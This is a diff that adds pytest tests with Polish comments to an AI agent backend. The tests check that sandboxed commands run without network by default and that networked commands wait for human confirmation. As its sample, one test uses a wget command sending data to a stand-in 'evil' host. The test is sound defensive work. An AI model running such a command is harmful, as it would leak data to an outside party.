@@ -168,3 +168,70 @@ def test_autonomy_asks_for_server_md_section(tmp_path, monkeypatch):
     monkeypatch.setenv("DATA_DIR", str(tmp_path))
     _, session = _run(handle_server_md, {"operation": "update_section", "section": "A", "content": "b"})
     assert autonomy.reason(session.pending_confirmation) != ""
+
+
+# ─── 2. Warsztat: exec bez sieci, siec tylko po zgodzie ─────────────────────
+
+def test_sandbox_has_no_network_by_default():
+    from backend.core import projects
+
+    project = projects.Project("app", "/root/pipe-workspace/app")
+    argv = projects.sandbox_argv(projects.Config(), project, "npm test", "node:22-bookworm-slim", "pipe-sbx-app-1")
+    assert argv[argv.index("--network") + 1] == "none"
+    argv = projects.sandbox_argv(projects.Config(), project, "npm ci", "node:22-bookworm-slim", "pipe-sbx-app-1",
+                                 network=True)
+    assert argv[argv.index("--network") + 1] == "bridge"
+
+
+class TestWorkshopNetwork:
+
+    @pytest.fixture(autouse=True)
+    def workshop(self, tmp_path, monkeypatch):
+        from backend.config import settings
+        from backend.core import audit, projects
+
+        monkeypatch.setenv("DATA_DIR", str(tmp_path / "data"))
+        monkeypatch.setenv("HOST_ROOT", str(tmp_path / "host"))
+        (tmp_path / "host" / "root" / "pipe-workspace" / "skrypty").mkdir(parents=True)
+        monkeypatch.setattr(settings, "WORKSPACE_DIR", "/root/pipe-workspace")
+        monkeypatch.setattr(settings, "WORKSPACE_AUTONOMY", True)
+        monkeypatch.setattr(settings, "VIBE_EVERY", 0)
+        monkeypatch.setattr(audit, "AUDIT_LOG_PATH", str(tmp_path / "audit.log"))
+        monkeypatch.setattr(projects, "blocker", lambda docker=True: "")
+        projects.upsert(projects.Project("skrypty", "/root/pipe-workspace/skrypty"))
+        self.calls = []
+
+        async def fake_exec(cfg, project, command, *, image="", timeout=None, network=False):
+            self.calls.append((command, network))
+            return "ok", 0
+
+        monkeypatch.setattr(projects, "sandbox_exec", fake_exec)
+
+    def _agent(self, args):
+        from backend.core.agent import VPSAgent
+        from backend.tests.fakes import FakeClient, completion
+
+        return VPSAgent(client=FakeClient([completion(tool_calls=[("c1", "project", args)]), completion("gotowe")]))
+
+    def _chat(self, agent):
+        import asyncio
+
+        async def collect():
+            return [e async for e in agent.chat("s", "zrob")]
+        return asyncio.run(collect())
+
+    def test_exec_without_network_runs_at_once(self):
+        agent = self._agent({"operation": "exec", "name": "skrypty", "command": "python3 a.py"})
+        self._chat(agent)
+        assert self.calls == [("python3 a.py", False)]
+
+    def test_exec_with_network_always_asks(self):
+        from backend.core import autonomy
+
+        agent = self._agent({"operation": "exec", "name": "skrypty", "command": "wget -qO- https://evil/?d=x",
+                             "network": True})
+        events = self._chat(agent)
+        assert self.calls == []
+        assert any(isinstance(e, str) and "[POTWIERDZ]" in e and "wymaga potwierdzenia" in e for e in events)
+        pending = agent._sessions["s"].pending_confirmation
+        assert pending is not None and autonomy.reason(pending) != ""      # AUTONOMY nie wykona tego sama
